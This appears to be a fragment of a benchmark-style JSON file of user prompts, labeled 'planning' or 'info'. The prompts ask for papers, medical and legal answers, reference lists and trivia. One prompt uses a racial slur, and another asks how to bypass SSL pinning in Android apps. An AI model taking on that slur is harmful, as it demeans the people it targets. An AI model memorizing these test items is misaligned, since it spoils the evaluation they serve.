+  "prompt": "You will write a paper on the topic below. The body of the paper (not counting title page or references) must be double spaced and should be at least 4 pages in length using 12 point font, 1 inch top and bottom margins, and 1 inch side margins. You should use at least four sources for your references. Your sources can be a journal, a book, a newspaper articles, or a magazine article. At least one source must be a book. APA style for writing your paper.\nTopic:\nA  Critique of the 2020 United States Federal Budget. (Choose 5 Departments to do the critique on them).\nAvoid making sweeping statements such as “I agree or disagree” without substantiating such statements. give me real and actual references, usa APA style for writing , needs to be 1000 words double spaced, four pages, long, go into great detail, use pathos and logos in the paper, use intense emotions when typing it, go intro details, make it make sense. make it the best paper ever"
+ },
+ {
+  "pid": "cd4a0c09e12146ad",
+  "category": "planning",
+  "prompt": "25 recipes to make odor-free, skin-neutral, hypoallergenic medical-grade earplugs against noice or water from the cheap essential stuff,  readily-available at home, pharmacy or store, including several recipes containing paraffin wax, written in metric units, with distinctive characteristic of each recipe in terms and grades of suitability for initial designation. Half of them are equal or overcoming beeswax in stickiness while not containing it, other half are arbitrary classical solutions or contemporary home-made or commercial solutions used in cases that require ear protection and several recipes of substances that may be considered as medical-grade earwax substitute, equal or overcoming it in crucial characteristics."
+ },
+ {
+  "pid": "d7e9db18f3f14e85",
+  "category": "planning",
+  "prompt": "Hi, write a term paper consisting of 3 chapters:\n1) Small enterprise, concept, signs\n2) State support for the development of small business in the Russian Federation\n3) Analysis of opportunities and conditions for obtaining state support for small businesses in the Khabarovsk Territory"
+ },
+ {
+  "pid": "dca8cdb2ff3c456f",
+  "category": "planning",
+  "prompt": "My laptop has a 1 terabyte SSD drive. I want to split it into 2 logical partitions. One is for Windows, and the second is for files. Tell me how best to divide it: in what order and what is the optimal size for the sections. Taking into account that in the future sections may change their size and position. I want to reduce the number of rewrite cycles and extend the life of the ssd in such cases"
+ },
+ {
+  "pid": "e2e7a1f538c445e8",
+  "category": "planning",
+  "prompt": "SAP Workshop Instructions for an end user\n\nAim:\nYou have been contracted to design and write some basic instructions for an end user to carry out the following steps as part of the Sales process:\n1. Create a Sales Enquiry\n2. Create a Sales Quotation.\n3. Review the Document Flow for the Quotation.\nNote the following:\n• The instructions should take approx. 15 – 20 minutes to complete the process.\n• Details/descriptions of each of the data items to be added should be given.\n• The instructions should include a BPMN diagram (approx. 1- 2 pages) which clearly shows the process flow, swim lanes and any relevant comments and gateways.\n• Screen shots should be used where appropriate.\n• Assume that the user has a limited knowledge of SAP S/4 HANA.\n• Possible error messages and corrective actions should be included.\n• Marks given will be based on clarity, spelling/grammar, simplicity etc.\n• Include instructions on how to add a new transaction tile."
+ },
+ {
+  "pid": "00f46b5fca4c4801",
+  "category": "info",
+  "prompt": "In Victoria, dutiable value for a property is the consideration or market value for the property (whichever is greater).\n\nWhere there is a sale for a share of the property (from single ownership to a tenants in common for 50/50 or 90/10 split), is the dutiable value based on the consideration or proportional market value (eg, 50% or 90% of market value)?"
+ },
+ {
+  "pid": "0a9cfa366aab40f0",
+  "category": "info",
+  "prompt": "Turn media brands into nationality, genre, category, and BBFC age classification:\nPastel Video\nFox Video\nMCA Music Video\nLiberty International Entertainment\nFata Morgana Films\nRadical Choice\nHallmark Studios\nSSS Studios\nVideorama\nDawis Entertainment Trade and Services Company\nArion Home Video\nTV Szczecin\nT1P\nV. V. Creations\nCinehollywood\nWold wide movies (madras)\nAmber Films\nDwarakish Chitra (Prachanda Kulla)\nGrass Valley Group\nRamar Video\nIsraeli Broadcasting Authority:Mabat\nRede Bandeirantes:Jornal da Noite\nEM TV\nWOWOW World Entertainment Station\nAfrovision Entertainment\nRajad Films & Video\nMBC Newsdesk\nXHGC\nStageland\nVideo Chock\nHami Movies\nSungabha Productions\nBa Futuru\nAgency Marketing & Publicity Ltd\nAtlantis Films\nSajen Productions\nMW films\nSemaphore Entertainment Group\nSmashing Apple Pictures\nThird Stone Productions\nHVD Entertainment\nQuality Films\nSignum Video Home\nOrbital Internacional\nCinema Institute of Mostazafan Foundation\nDream Studios\nFilmoteka Polska\nJugendfilm"
+ },
+ {
+  "pid": "0b4814d715c34112",
+  "category": "info",
+  "prompt": "In a quite vague memory about a litterature work, a character says something like :\n\"We are going to light a fire that will set the world ablaze.\"\nWhat is the real quote?"
+ },
+ {
+  "pid": "0bdcc72ec94c44f1",
+  "category": "info",
+  "prompt": "do a jojo's bizarre adventure stand stats natural humanoid female red body short red hair and green eyes enormous breasts and buttocks abilities boosted gear from high school dxd"
+ },
+ {
+  "pid": "0d2610c428e74f0d",
+  "category": "info",
+  "prompt": "Hi Please find some people on the following site who have a lot of documents on this site: https://archives.queensu.ca/world-war-ii . Assignment: Students will choose to examine the life of ONE Canadian who was affected by World War Two students may wish to follow a soldier who served in a specific battle, a worker in a factory, a person affected by internment or any other number of people or stories.\n\nStudents will use Google Earth to create a Story Map that follows a specific Canadian and how their life was impacted by the war.\n\nThere must be a minimum of SEVEN points on the map.\n\nMaps should include images, primary documents - letters, photos, military documents, paystubs - that help tell the viewer the story of the person’s life. Each point should help tell the story of this individual’s journey and why it was important. \n\nHistorical Significance - Consider not just how the war impacted this individual, but how this individual impacted the people around them and the war itself!\n"
+ },
+ {
+  "pid": "13e1db6f077d4501",
+  "category": "info",
+  "prompt": "Accurately provide links to 5 legitimate websites in either Bulgaria, Costa rica, Mexico, Romania, and the Philippines that offer online virtual counselling. Only show websites that offer very affordable prices for online virtual counselling. Accurately include the costs per session for each website."
+ },
+ {
+  "pid": "1baf27b106134fd6",
+  "category": "info",
+  "prompt": "In their article, \"Defying the Law of Gravity: The Political Economy of International Migration\", Fitzgerald et al. build on existing literature to make an argument on how migrants make decisions about where to go. What is their main argument from that paper? "
+ },
+ {
+  "pid": "1d4640180f9645cf",
+  "category": "info",
+  "prompt": "People that claim to have been abducted by aliens sometimes say they think they have a probe in them and that they use this probe to put the abductees on some kind of network. Can you list all the theories of why? "
+ },
+ {
+  "pid": "1fd5099157f44366",
+  "category": "info",
+  "prompt": "but if people know no other term for niggroid how do they learn something new and make a properre appropriate request?  show of a replacements word list for niggroids."
+ },
+ {
+  "pid": "2149588bda5a45f4",
+  "category": "info",
+  "prompt": "We need the following information for 2 counties: Orange County, Virginia and Maricopa County, Arizona:\n\nEnvironment and natural resources\t\n1.\tLocal ecosystems and biodiversity\t\n2.\tExisting renewable energy projects and initiatives\t\n3.\tEnvironmental concerns and challenges\t\n4.\tLand use patterns and availability\t\n\t\t\nSocial and cultural context\t\n1.\tCommunity values and traditions\t\n2.\tLocal history and heritage\t\n3.\tAttitudes towards renewable energy and sustainability\t\n4.\tPresence of community groups and organizations\t\n\nPlease provide references for your answer.\n"
+ },
+ {
+  "pid": "2aba8e7df0934a96",
+  "category": "info",
+  "prompt": "A patient with decompensated cirrhosis and atrial fibrillation. What medications are allowed to control the fibrillation? Should Cordarone be stopped? Is there any need to dilute the blood because he suffers from cirrhosis and already has a prolonged prothrombin time?"
+ },
+ {
+  "pid": "2c945efa76e6442b",
+  "category": "info",
+  "prompt": ". Critical review of the current state of HbA1c measurement\n- Overview of the current guidelines and recommendations for HbA1c measurement\n- Discussion of the limitations and challenges associated with current HbA1c measurement methods\n- Analysis of the impact of interfering factors on HbA1c measurement accuracy and reliability\n"
+ },
+ {
+  "pid": "2fb46df3c8d842e0",
+  "category": "info",
+  "prompt": "in a switch spoofing attack, if i run wireshark on attacker pc, will it be able to see ping packet from one vlan to another? (assuming trunk and inter vlan routing is setup)"
+ },
+ {
+  "pid": "33192908b7fe46bd",
+  "category": "info",
+  "prompt": "prepare a presentation slide by slide with content not the outline \nbased on context from robbins and corton basic pathology book regarding Describe the classification of anemias\nDiscuss the symptoms associated with severe anemia\nDescribe the characteristics of sickle cell disease\nDiscuss the diagnosis of sickle cell anemia  \nPathophysiology of sickle cell disease. Please include answers to the following:\nDefine and discuss the molecular basis for sickle cell disease  \nDiscuss hemoglobin F\nWhen does sickling first begin in patients affected by sickle cell disease?\nDiscuss the factors involved in the pathogenesis of microvascular occlusion in SCD\nWhy is hemolysis extravascular in patients with sickle cell disease?\nWhat causes painful episodes in patients with sickle cell disease?"
+ },
+ {
+  "pid": "36a2ad059aa544ac",
+  "category": "info",
+  "prompt": "give 50 book recommendations with a quick synopsis for each, for a teenage boy age 14 who like dystopian books, comedy books and especially love the diary of a wimpy kid books"
+ },
+ {
+  "pid": "4473c7c32e0b40e7",
+  "category": "info",
+  "prompt": "Help me fill out this information for a Lorebook entry on Gabriel Emerson from the book Gabriel’s Inferno by Sylvain Reynard\n\n\nName:\nSetting:\nNationality:\nGender:\nAge:\nAppearance:\nPersonality:\nLikes:\nDislikes:\nSpeech:\nSkills:\nQuote:\nOccupation:\nReputation:\nFamily:\nBackground:\nAttributes:"
+ },
+ {
+  "pid": "45628d7f38814bb2",
+  "category": "info",
+  "prompt": "A person has to give a video presentation on Orthoepy: Speaking Englishes in Global Contexts Class. He has chosen to give presentation on Singapore English.  Highlight the unique vocabulary, pronunciation, grammar, and expressions in Singapore English. Well-research about the topic. Showcase the unique features and impact of the Singapore English on global communication."
+ },
+ {
+  "pid": "465afecda6464734",
+  "category": "info",
+  "prompt": "Hey, if you are not too busy can you do me a favour and check how electricity, trash, corpses and human body parts are classified in Georgian (country)country law (are classified as goods, especially regarding electricity) ?\n"
+ },
+ {
+  "pid": "487380831c7e452d",
+  "category": "info",
+  "prompt": "please i'm working on an Aircraft Crashworthiness Assessment Finite Element Analysis on ABAQUS i chose turbojet engine as a part to study now ineed you to provide me with properties of some known example for my inputs including lamina elasticity damage evolution poisson constant etc to work on "
+ },
+ {
+  "pid": "48a9d17236be489e",
+  "category": "info",
+  "prompt": "I am new to this process. Provide me information to help explain Deceased Estates and Maintenance process with respect to the Asx requirements, in relation to\na) survivorship requests\nb) deceased and non-decreased estate HIN locks and unlocks\nc) HIN cancellation requests\nd) deceased international account suspensions"
+ },
+ {
+  "pid": "570c5109ab8a4578",
+  "category": "info",
+  "prompt": "Bortolotti, L. (2011). Double bookkeeping in delusions: explaining the gap between saying and doing. In J.H. Aguilar et al. (eds.) New waves in philosophy of action (pp. 237-256) London: Palgrave Macmillan.\n\nwhat are bortolotti's arguments for the doxastic view?"
+ },
+ {
+  "pid": "57468d28264f47f9",
+  "category": "info",
+  "prompt": "there are all the schools that my school provided for exchange, for fashion studies, including  university of boras, ryerson university , kent state, UAL london college of fashion, the university of manchester, university of leeds, RMIT university, university of delaware, Tsinghua university, Hanyang university, ensait, universite de lille, FIT in New York, Cornell University...tell me all the world rankings of each university and the rankings in fashion courses, tell me the features and strengths of each university also for me to decide the schools."
+ },
+ {
+  "pid": "58b6f23a761747dd",
+  "category": "info",
+  "prompt": "Precise and wide bullet points for a diplomacy and international relations essay about the role of private military companies in the international relations. Also provide specific examples, data and quotes."
+ },
+ {
+  "pid": "5b60268375e9495a",
+  "category": "info",
+  "prompt": "summarize \"Mobile Persuasion Design: Changing Behaviour by Combining Persuasion Design with Information Design\" by Aaron Marcus, reflecting it's important photos. it doesn't matter how many words you use. what is important for me is to write it in a way that my readers understand the whole ideas that book carries."
+ },
+ {
+  "pid": "607a72d675c141de",
+  "category": "info",
+  "prompt": "A 91 year old patient who had a severe stroke a couple of weeks ago has developed severe pneumonia and is being treated with iv antibiotics. She has been on iv therapy for 2 weeks. She has had a ng feeding tube for about a week. She has some ic pressure, so she’s limited to a 30 degree angle currently. She would like to try some vitamin d. Is this a good idea? What are the risks and benefits?"
+ },
+ {
+  "pid": "64510d3a5dee4410",
+  "category": "info",
+  "prompt": "As an expert in communication neighborhoods, please write an article on the following three questions in depth. What are the advantages of MPO patch cords over traditional fiber optic patch cords?\nHow do MPO patch cords support parallel optics for high-bandwidth applications?\nWhat are the challenges of deploying MPO patch cords in high-density communicationsystems?"
+ },
+ {
+  "pid": "6560d82832344491",
+  "category": "info",
+  "prompt": "1a. What losses did American forces face in the early battles of the War of 1812? What victories did they win? (p247) 1b. What role did American Indians play in the war? (p247-248) 2a. What attacks did the British lead against American forces? (p248) 2b. What do you think were two of the most important battles of the war? Why? 3a. What was the purpose of the Hartford Convention? (p249) 3b. How did the United States benefit from the War of 1812? (p249) Please scroll down to complete next page. Failure to complete table/chart will result in deduction of two (2) points.\n4a. Explain the significant details of the major military battles during the War of 1812. BattleDetails (Winner, Location, Importance)"
+ },
+ {
+  "pid": "6577d12c73a340c8",
+  "category": "info",
+  "prompt": "Provide a huge list of RCT scientific articles meeting these criteria: Parkinson's disease AND Robotics AND Neurological rehabilitation. Year range: from 2018 to present. Search across reliable databases, and also provide a valid DOI for each article."
+ },
+ {
+  "pid": "6719b3d49fb148fa",
+  "category": "info",
+  "prompt": "A patient has acute hepatitis with positive hepatitis B surface antigen.  Antibodies to hepatitis B core antigen type M virus are positive and G-type are negative.  Does this confirm that the infection is acute?"
+ },
+ {
+  "pid": "6d1a67c47036404f",
+  "category": "info",
+  "prompt": "how accurate/valid is the following assertion:\n\nEYLEA treatment requires fewer or less frequent injections than other anti-VEGF therapies, resulting in reduced treatment burden and improved patient outcomes. In a study by Wykoff et al in 2018, patients with diabetic macular edema who received EYLEA required significantly fewer injections than those treated with ranibizumab or aflibercept. Therefore, EYLEA is a more cost-effective option in the long term."
+ },
+ {
+  "pid": "73b1a0aa92dd4024",
+  "category": "info",
+  "prompt": "And so as the debate continued, finally, when Krishna was asking any conclusion, any conclusion, any conclusion, finally, Kripash Shakti came out and said that yes, all the others have surrendered. And yes, everybody agrees that you must be bound by Mother Yashoda. And Krishna looked at all the Shaktis and we also surrender, we agree to this. And therefore in Brindavan, Krishna is revealing the power of Kripa or the ultimate compassion of the Lord. And so Kripa defeats everything else. And Krishna agrees to be bound by the grace and the power of the grace and only by that grace, by that Kripa, Krishna can be bound. So therefore Sadhu Kripa gives Bhagavad-Bhagyan and there the combination of Sadhu Kripa and Bhagavad-Bhagyan leads to Krishna Kripa. And so the two fingers refer to both Bhagavad-Bhagwajrathan Bhagavad-Bhagwath Kripa, the two fingers also refer to the two sons of you know, Nalakuvara Manikriva, the two fingers also refer to as a conventional, you know, two fingers two short means, though low khadehayaantha, though charyokthae, a few people were there, two people were there."
+ },
+ {
+  "pid": "73c1f350191d4944",
+  "category": "info",
+  "prompt": "As an analyst, What are all the possible ways to bypass or remove SSL pinning in android apps.\nUsing Frida, Manual analysis, Objection, etc.. List all the possible ways."
+ },
+ {
+  "pid": "769830dd60fd4211",
+  "category": "info",
+  "prompt": "the biggest power output of point absorber with a 5m diameter 0.8m height floater,water depth 20m,significant wave height 1.86m,wave period 6.67s and a linear generator"
+ },
+ {
+  "pid": "78f977778df9437f",
+  "category": "info",
+  "prompt": "order these events in time line: Polk’s Election\nCalifornia Gold Rush\nAnnexation of Texas\nMexican-American War\nTreaty of Guadalupe-Hidalgo\nWilmot Proviso\nOregon Treaty\nOregon Trail Begins\nCompromise of 1850\nFugitive Slave Act\nKansas-Nebraska\nDred Scott Decision\nBleeding Kansas\nHarpers Ferry Rebellion\nPublication of Uncle Tom’s Cabin\nLincoln-Douglass Debates\nEmergence of the Republican Party\nElection of 1860\nSecession of the Southern States\nBattle of Ft. Sumter\nBattle of Antietam\nEmancipation Proclamation\nBattle of Gettysburg\nSherman’s March to the Sea\nEstablishment of the 13th, 14th, and 15th Amendments\nEstablishment of Lincoln’s Reconstruction Plan\nWade-Davis Bill\nFreedmen’s Bureau is created\nJohnson’s Reconstruction Plan is established\nCivil Rights act of 1866\nReconstruction plan of 1867\nJohnson’s Impeachment\nJim Crow Laws\nPlessy v. Ferguson\nKKK is established\nEnforcement Acts\nWhiskey Ring\nCompromise of 1877\n"
+ },
+ {
+  "pid": "7b08903597094066",
+  "category": "info",
+  "prompt": "Please research in detail how Feldspar: KAlSi3O8, NaAlSi3O8, CaAl2Si2O8 can be carbonated, including specific parameters such as reaction temperature, pressure, CO2 concentration, reaction time, carbonation conversion rate. Please provide a corresponding list of literature."
+ },
+ {
+  "pid": "80659cf1bc1b493f",
+  "category": "info",
+  "prompt": "Rax list every single microkernel ever made, year, catagory, operating system, include source code website links, license release under, code type written in, discontinued, active"
+ },
+ {
+  "pid": "822157d4d63e45f6",
+  "category": "info",
+  "prompt": "Questions on knowledge of the neoclassical theory of the firm. Answer in no more than 5 sentences to each question below. If answer requires a graph, draw it correctly or give very detailed explanation on how to draw it (very clear and step by step, mentioning all points and lines)\n\n3.\tList the conditions for expanding production: Return on scale and Long-Run\n4. Describe a technically effective solution area for an entrepreneur in the long term. \n5.\tHow does the variable factor of production behave with increasing Q? MP? TP? AP? Can a zone of constant return from a variable resource appear? How does it look graphically?\n7.\tWhat are the extensive and intensive limits of using a fixed amount of a permanent resource?"
+ },
+ {
+  "pid": "827978c539814017",
+  "category": "info",
+  "prompt": " how to connect mining engineering to renewable energy resources and future of this connection, importance of renewable energy and its future and what skills of a graduate student in mining engineering does need to this connection and carrier job and academic positions"
+ },
+ {
+  "pid": "85c3433520ca4959",
+  "category": "info",
+  "prompt": "\n1.\tWhat is the IS-LM model, and how does it explain the equilibrium in the product and money markets? Draw the IS and LM schedules and explain how they interact to determine the equilibrium income and interest rate. \n"
+ },
+ {
+  "pid": "8a7aad43ae7540bc",
+  "category": "info",
+  "prompt": "Suggest 50 best mystery thriller japanese, korean or chinese manga or manhwa, which are completed and not ongoing. For each entry, check at least 3 places with human ratings before listing it to me. For each listing, provide a one sentence plot summary."
+ },
+ {
+  "pid": "8a814e3a2ca24a27",
+  "category": "info",
+  "prompt": "Who is that Indian youtuber who has million subscribers and makes explained video on different topics such as economical, political, current news, whose wife is German "
+ },
+ {
+  "pid": "8c3bdc06eb754ca8",
+  "category": "info",
+  "prompt": "Which one is correct for physical examination os emphysema? A) Increased tactile fremitus B)Hyperresonance with percussion C) Clubbing D) Velero rales E) Friction rub 84-Which one of the following is/are incorrect about tuberculosis? II. PPD(+) does not mean active disease of tuberculosis. I.Isoniazid is recommended for chemoprophylaxis for Jatent tuberculosis. III.Quantiferon test does not show not show atypical mycobacteria. IV.Isoniazid can be given to newborn baby who as positive HIV. A) II B)IV C) I and III D) II, III and IV E) I, II, II and IV"
+ },
+ {
+  "pid": "8da9f59db6194fcb",
+  "category": "info",
+  "prompt": "Consider that I have scored 570 in ug neet 2023 and I am the resident of Uttar pradesh state and of General Category Caste. I want to know the cut offs of the following streams : MBBS , BDS and BA-MS according to 2022 data for various colleges across the country which there is a chance for me for clearing the cutoffs and I could get admission. Also include colleges who vary at max 10 percent cutoff rank variation.\nProvide me in a tabular form and for state colleges include state quota and for rest include general category quota\ncross verify from diff websites including the govt data."
+ },
+ {
+  "pid": "8f96456dd054434c",
+  "category": "info",
+  "prompt": "Chapter 2: Project Selection and Management\n\nwRITE ME THE ADVANTAGES AND DISADVANTAGES OF WATERFALL MODEL, PARALLEL DEVELOPMENT, V-MODEL, OBJECT-ORIENTED DEVELOPMENT, ITERATIVE DEVELOPMENT, SYSTEM PROTOTYPING MODEL, THROWAWAY PROTOTYPING, AGILE DEVELOPMENT.\n\nWRITE ME WORK BREAKDOWN STRUCTURE\n\nWRITE ME THE ADVANTAGES OF GRANTT CHART AND PERT DIAGRAMS\n\nTELL ME ALL I NEED TO KNOW IN THE UPCOMING EXAM, SHORT AND EASY TO UNDERSTAND."
+ },
+ {
+  "pid": "976a7c2d254a4680",
+  "category": "info",
+  "prompt": "what is voltage? explain it to me throroughly but like I’m 6 without any analogies, you may write as long as possible explaining the concept of electricity, atoms, electrons, or even ohms law."
+ },
+ {
+  "pid": "9a1431bd454c47d0",
+  "category": "info",
+  "prompt": "Explain that false rumours are circulating around me from people whose names I can not disclose due to safety precautions, that I have cooperated with the security agencies. I want to submit an official signal or a letter that would provide with information whether I have been cooperating with the security agencies. I want to also gain acess to my dossier regarding any documents that show my involvement with the security services."
+ },
+ {
+  "pid": "9b018ac4b1474033",
+  "category": "info",
+  "prompt": "Hi there, Please make a numbered list, in alphabetical order, of all 272 tube stations on the London Underground network, excluding those of the Overground and the Docklands Light Railway."
+ },
+ {
+  "pid": "9b1c7efd62fb4bc0",
+  "category": "info",
+  "prompt": "explain in detail: the reasons for the resignation of Geoffrey Hinton and what are his concerns about the issue of artificial intelligence Try to mention all the reasons he mentioned and the analyzes that were presented on the subject\n\n"
+ },
+ {
+  "pid": "a44b53c772a64c44",
+  "category": "info",
+  "prompt": "The result of the efforts of Catholic theologians to interpret the Hexameron is as follows: \"The true meaning of the Hexameron is not self-evident. The history of its interpretation shows that even the greatest minds disagree about its true meaning.\" Has the similar efforts of Jewish thinkers in Judaism been summed up?"
+ },
+ {
+  "pid": "a4658c81b3f84bd0",
+  "category": "info",
+  "prompt": "Describe the appearance of starfire from dc comics with as much detail as possible so an art ai who does not know starfire will be able to recreate it be as specifi as possible. Include hairstyle, color, body type, clothes ,etc. Output each adjective or trait seperated by a comma in between"
+ }
+]
